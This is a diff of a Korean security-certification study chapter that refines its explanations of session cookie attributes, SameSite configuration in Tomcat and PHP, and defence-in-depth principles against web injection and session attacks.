@@ -1204,7 +1210,7 @@ Set-Cookie: JSESSIONID=9D41E7A2C08B5F36E1D4A7C29B0F6E13; Path=/; Secure; HttpOnl
 <tbody>
 <tr><td><code>Secure</code></td><td>HTTPS 연결에서만 쿠키를 보낸다</td><td>평문 HTTP 요청 하나로 세션 ID가 도청된다</td></tr>
 <tr><td><code>HttpOnly</code></td><td>스크립트(<code>document.cookie</code>)가 읽지 못한다</td><td>XSS 한 번으로 세션 ID가 유출된다</td></tr>
-<tr><td><code>SameSite=Lax</code>/<code>Strict</code></td><td>다른 사이트에서 시작한 요청에 쿠키를 싣지 않는다(Lax는 최상위 GET 이동만 허용)</td><td>CSRF 완화 장치 하나가 빠진다</td></tr>
+<tr><td><code>SameSite=Lax</code>/<code>Strict</code></td><td>다른 사이트에서 시작한 요청에 쿠키를 싣지 않는다. <code>Strict</code>는 다른 사이트의 링크를 눌러 들어오는 최상위 GET 이동에도 싣지 않고(그래서 외부 링크로 들어오면 로그인이 풀린 것처럼 보인다), <code>Lax</code>는 그 최상위 GET 이동에만 싣는다</td><td>CSRF 완화 장치 하나가 빠진다</td></tr>
 <tr><td><code>Expires</code>/<code>Max-Age</code> 없음</td><td>브라우저를 닫으면 사라지는 세션 쿠키</td><td>(있으면) 디스크에 남는 지속 쿠키(Persistent Cookie)가 되어 공용 PC에 남는다</td></tr>
 </tbody>
 </table>
@@ -1279,6 +1285,7 @@ session.invalidate();</code></pre>
 <li>web.xml 8행: URL 재작성으로 세션 ID를 URL에 싣는 방식을 끈다. URL의 세션 ID는 Referer 헤더·로그·북마크로 새고, 세션 고정에 쓰인다.</li>
 <li>php.ini의 <code>use_strict_mode</code>는 공격자가 임의로 지어낸 ID를 서버가 받아들이지 않게 해 세션 고정을 어렵게 한다. PHP의 로그인 처리에서는 <code>session_regenerate_id(true)</code>로 ID를 다시 발급한다.</li>
 <li>로그아웃에서 쿠키만 지우고 서버 세션을 남겨 두면 복사해 둔 ID로 계속 쓸 수 있다(그림 K11-18의 시험).</li>
+<li>web.xml의 <code>cookie-config</code>에는 <code>http-only</code>·<code>secure</code> 같은 전용 항목은 있지만 SameSite 전용 항목은 없다. 그래서 자바 쪽은 컨테이너 설정으로 붙인다. 톰캣이라면 <code>context.xml</code>에 <code>&lt;CookieProcessor sameSiteCookies="lax"/&gt;</code>처럼 쓰고, 컨테이너 설정을 쓸 수 없으면 응답 필터에서 <code>Set-Cookie</code> 헤더 끝에 <code>SameSite=Lax</code>를 덧붙인다. PHP는 위 php.ini의 <code>session.cookie_samesite</code>로 정한다.</li>
 </ul>
 
 <div class="tip"><strong>답안 쓰는 법</strong>
@@ -1292,7 +1299,7 @@ session.invalidate();</code></pre>
 <ul>
 <li>세션 고정 대책을 "타임아웃 단축"이나 "HttpOnly"로 쓰면 틀린다. 고정 공격은 ID를 훔치지 않으므로, 로그인 시 재발급만이 직접 대책이다.</li>
 <li>세션 ID의 안전성은 길이가 아니라 엔트로피로 판단한다. 긴 값도 "아이디+시각"을 인코딩한 것이면 예측된다.</li>
-<li>2026판 기반시설 가이드는 세션 만료 설정, 예측 가능한 세션 ID, 고정된 세션 ID 발행을 "불충분한 세션 관리" 한 항목에서 점검한다. 옛 판을 따른 교재에는 "세션 예측", "불충분한 세션 만료", "세션 고정"이 따로 나오기도 하므로 세 이름 모두 알아 둔다. 지문이 생성·갱신·만료 가운데 어느 단계의 문제를 보여 주는지 먼저 구분한다.</li>
+<li>2026판 기반시설 가이드는 세션 만료 설정, 예측 가능한 세션 ID, 고정된 세션 ID 발행을 "불충분한 세션 관리" 한 항목에서 점검한다. 옛 판을 따른 교재에는 "세션 예측", "불충분한 세션 만료", "세션 고정"이 따로 나오기도 하므로 세 이름 모두 알아 둔다. 지문이 생성·갱신·만료 가운데 어느 단계의 문제를 보여 주는지 먼저 구분한다. 쿠키에 담긴 권한·사용자 값을 바꿔 보는 시험은 "쿠키 변조"(10절), 세션 ID나 중요 정보가 평문 HTTP로 오가는지는 "데이터 평문 전송"(13절 표)에서 따로 본다.</li>
 </ul>
 </div>
 
@@ -1316,7 +1323,7 @@ Apache Tomcat/9.0.83</code></pre>
 <li>4행: 스프링(Spring) 기반이라는 사실과 데이터 접근 방식(JDBC)이 드러난다.</li>
 <li>6~7행: DBMS 종류(MySQL)와 드라이버가, 그리고 SQL 문법 오류라는 사실이 드러난다. 2절의 SQL 인젝션 진단 근거가 바로 이 줄이다. 실제 화면에서는 감싼 예외와 원인 예외가 "Exception", "Root Cause" 같은 제목으로 나뉘어 나오는데, 여기서는 제목 줄을 줄였다.</li>
 <li>8행: 내부 패키지·클래스 이름과 소스 줄 번호. 스택 트레이스(Stack Trace)는 코드 구조를 그대로 보여 준다.</li>
-<li>10행: WAS(Web Application Server) 종류와 정확한 버전. 그 버전의 알려진 취약점을 찾는 출발점이 된다(값은 예시, 출력 형식은 줄였다).</li>
+<li>10행: WAS 종류와 정확한 버전. 그 버전의 알려진 취약점을 찾는 출발점이 된다(값은 예시, 출력 형식은 줄였다).</li>
 </ul>
 
 <figure class="fig">
@@ -1368,25 +1375,33 @@ expose_php     = Off     ; X-Powered-By: PHP/x.y 헤더 제거</code></pre>
 <!-- ====================================================== 13 -->
 <h2 id="s13">13. 대응의 공통 원리</h2>
 
-<p>2~12절의 대응을 모으면 다섯 가지 원리로 줄어든다. 서술형에서 "대응 방안을 쓰시오"가 나오면 근본 대책(구조 분리·인코딩·서버 측 권한 확인) 하나를 먼저 쓰고 보완 대책을 덧붙인다. 입력 검증(Input Validation)은 거의 모든 취약점에 들어가는 공통 보완책이지만, 단독으로는 근본 대책이 되지 못한다.</p>
+<p>2~12절의 대응을 모으면 그림 K11-20의 다섯 겹, 곧 다섯 가지 원리로 줄어든다.</p>
+<ol>
+<li><strong>구조 분리</strong>: 값이 문법이 되지 못하게 한다. SQL 바인딩, 셸 없는 인자 배열, 파일은 ID로 지정, 출력 문맥별 인코딩(2·3·6·8·9절). 인젝션 계열의 근본 대책이다.</li>
+<li><strong>권한 확인</strong>: 요청마다 서버가 소유자·역할·본인 의사(토큰)를 확인한다(4·10·11절). CSRF·파라미터 변조·IDOR의 근본 대책이다.</li>
+<li><strong>입력 검증</strong>(Input Validation): 서버 측 허용 목록으로 형식이 분명한 값을 거른다. 모든 절에 들어가는 공통 보완책이다.</li>
+<li><strong>최소 권한</strong>: 웹 서버·DB 계정의 권한을 줄여, 뚫렸을 때의 피해를 줄인다. 보완책이다.</li>
+<li><strong>WAF</strong>: 알려진 공격 문자열을 걸러 시간을 번다. 원리라기보다 앞 넷을 받치는 보완·탐지 장치다.</li>
+</ol>
+<p>서술형에서 "대응 방안을 쓰시오"가 나오면 근본 대책(구조 분리·인코딩·서버 측 권한 확인) 하나를 먼저 쓰고 보완 대책을 덧붙인다. 입력 검증은 거의 모든 취약점에 들어가는 공통 보완책이지만, 단독으로는 근본 대책이 되지 못한다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 270" role="img" xmlns="http://www.w3.org/2000/svg"><title>웹 애플리케이션 대응의 계층</title><defs><marker id="k11a21" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
 <rect x="10" y="110" width="80" height="50" rx="6" class="bx-cipher"/><text x="50" y="140" class="t-c">요청</text>
-<rect x="110" y="40" width="110" height="190" rx="8" class="bx-note"/><text x="165" y="128" class="t-c t-b">WAF</text><text x="165" y="150" class="t-c t-s">보완·탐지</text>
-<rect x="240" y="40" width="110" height="190" rx="8" class="bx-proc"/><text x="295" y="118" class="t-c t-b">입력 검증</text><text x="295" y="140" class="t-c t-s">서버 측</text><text x="295" y="158" class="t-c t-s">허용 목록</text>
-<rect x="370" y="40" width="110" height="190" rx="8" class="bx-key"/><text x="425" y="118" class="t-c t-b">권한 확인</text><text x="425" y="140" class="t-c t-s">요청마다</text><text x="425" y="158" class="t-c t-s">소유자·역할</text>
-<rect x="500" y="40" width="110" height="190" rx="8" class="bx-key"/><text x="555" y="104" class="t-c t-b">구조 분리</text><text x="555" y="126" class="t-c t-s">바인딩·인자 배열</text><text x="555" y="144" class="t-c t-s">ID로 파일 지정</text><text x="555" y="162" class="t-c t-s">출력 인코딩</text>
-<rect x="630" y="40" width="80" height="190" rx="8" class="bx-plain"/><text x="670" y="128" class="t-c t-s">최소 권한</text><text x="670" y="146" class="t-c t-s">실행</text>
+<rect x="110" y="40" width="110" height="190" rx="8" class="bx-note"/><text x="165" y="66" class="t-c t-s">[보완]</text><text x="165" y="128" class="t-c t-b">WAF</text><text x="165" y="150" class="t-c t-s">보완·탐지</text>
+<rect x="240" y="40" width="110" height="190" rx="8" class="bx-proc"/><text x="295" y="66" class="t-c t-s">[보완]</text><text x="295" y="118" class="t-c t-b">입력 검증</text><text x="295" y="140" class="t-c t-s">서버 측</text><text x="295" y="158" class="t-c t-s">허용 목록</text>
+<rect x="370" y="40" width="110" height="190" rx="8" class="bx-key"/><text x="425" y="66" class="t-c t-sb">[근본]</text><text x="425" y="118" class="t-c t-b">권한 확인</text><text x="425" y="140" class="t-c t-s">요청마다</text><text x="425" y="158" class="t-c t-s">소유자·역할</text>
+<rect x="500" y="40" width="110" height="190" rx="8" class="bx-key"/><text x="555" y="66" class="t-c t-sb">[근본]</text><text x="555" y="104" class="t-c t-b">구조 분리</text><text x="555" y="126" class="t-c t-s">바인딩·인자 배열</text><text x="555" y="144" class="t-c t-s">ID로 파일 지정</text><text x="555" y="162" class="t-c t-s">출력 인코딩</text>
+<rect x="630" y="40" width="80" height="190" rx="8" class="bx-plain"/><text x="670" y="66" class="t-c t-s">[보완]</text><text x="670" y="128" class="t-c t-s">최소 권한</text><text x="670" y="146" class="t-c t-s">실행</text>
 <path d="M90 135 L110 135" class="ln" marker-end="url(#k11a21)"/>
 <path d="M220 135 L240 135" class="ln" marker-end="url(#k11a21)"/>
 <path d="M350 135 L370 135" class="ln" marker-end="url(#k11a21)"/>
 <path d="M480 135 L500 135" class="ln" marker-end="url(#k11a21)"/>
 <path d="M610 135 L630 135" class="ln" marker-end="url(#k11a21)"/>
-<text x="490" y="28" class="t-c t-sb">근본 대책(노란 두 겹)</text>
+<path d="M372 34 L372 26 L608 26 L608 34" class="ln"/><text x="490" y="18" class="t-c t-sb">근본 대책 두 겹</text>
 <text x="360" y="256" class="t-c t-s">한 겹이 뚫려도 다음 겹이 피해를 줄이는 심층 방어. 오류 일반화·로그 모니터링은 모든 겹에 걸친다</text>
 </svg>
-<figcaption><b>그림 K11-20</b> 대응의 계층. 노란 두 겹 가운데 "구조 분리"가 인젝션 계열의 근본 대책이고, "권한 확인"이 CSRF·파라미터 변조·IDOR의 근본 대책이다. 웹 방화벽은 알려진 공격 문자열을 걸러 주는 보완책이다.</figcaption>
+<figcaption><b>그림 K11-20</b> 대응의 계층. 겹마다 [근본]·[보완]을 적었다. [근본] 두 겹(노란색) 가운데 "구조 분리"가 인젝션 계열의 근본 대책이고, "권한 확인"이 CSRF·파라미터 변조·IDOR의 근본 대책이다. 웹 방화벽은 알려진 공격 문자열을 걸러 주는 보완책이다.</figcaption>
 </figure>
 
 <div class="tbl-wrap">
@@ -1427,7 +1442,7 @@ expose_php     = Off     ; X-Powered-By: PHP/x.y 헤더 제거</code></pre>
 <table>
 <thead><tr><th>점검 항목(2026판)</th><th>취약 판정 기준</th><th>대책</th><th>함께 볼 곳</th></tr></thead>
 <tbody>
-<tr><td>코드 인젝션의 나머지 유형(LDAP[Lightweight Directory Access Protocol], SSI, XPath, XML, SSTI 인젝션 등)</td><td>입력이 LDAP 필터·SSI 지시자(Directive)·XPath 식·XML 문서(외부 개체 선언)·서버 템플릿 문법으로 해석된다</td><td>SQL과 같은 원리: 값과 구조 분리(매개변수화 질의, 템플릿에는 값만 전달), XML 파서의 외부 개체 처리 끄기, 특수문자 이스케이프</td><td>2·6절, <a href="../../pilgi/vol2-concepts/s23-web-security-concept.html#s3">필기 SECTION 23의 3절</a>(XXE)</td></tr>
+<tr><td>코드 인젝션의 나머지 유형(LDAP[Lightweight Directory Access Protocol], SSI[Server-Side Includes, HTML 안의 서버 지시문], XPath[XML Path Language, XML 문서 검색식], XML, SSTI[Server-Side Template Injection, 서버 템플릿 삽입] 인젝션 등)</td><td>입력이 LDAP 필터·SSI 지시자(Directive)·XPath 식·XML 문서의 외부 개체 선언(XXE, XML External Entity)·서버 템플릿 문법으로 해석된다</td><td>SQL과 같은 원리: 값과 구조 분리(매개변수화 질의, 템플릿에는 값만 전달), XML 파서의 외부 개체 처리 끄기, 특수문자 이스케이프</td><td>2·6절, <a href="../../pilgi/vol2-concepts/s23-web-security-concept.html#s3">필기 SECTION 23의 3절</a>(XXE)</td></tr>
 <tr><td>약한 비밀번호 정책</td><td>짧거나 단순한 비밀번호가 가입·변경 때 허용되고, 로그인 실패 횟수 제한이 없어 무차별 대입이 된다</td><td>길이·문자 조합 규칙, 연속 실패 시 지연·잠금</td><td><a href="../../pilgi/vol2-concepts/s09-authentication-concept.html#s2">필기 SECTION 09의 2절</a></td></tr>
 <tr><td>불충분한 인증 절차</td><td>정보 수정·결제 같은 중요 기능에서 재인증이 없거나, 인증 결과를 클라이언트 값으로 판단해 인증 단계를 건너뛸 수 있다</td><td>중요 기능 재인증, 인증 결과는 서버 세션에서만 확인</td><td>4절(재인증), 10절</td></tr>
 <tr><td>취약한 비밀번호 복구 절차</td><td>본인 확인이 약하거나, 새 비밀번호를 화면에 바로 보여 주거나, 예측 가능한 임시 비밀번호를 준다</td><td>등록된 수단으로 일회용·유효 시간이 있는 재설정 수단 전달, 재설정 뒤 기존 세션 폐기</td><td>11절(세션 폐기)</td></tr>
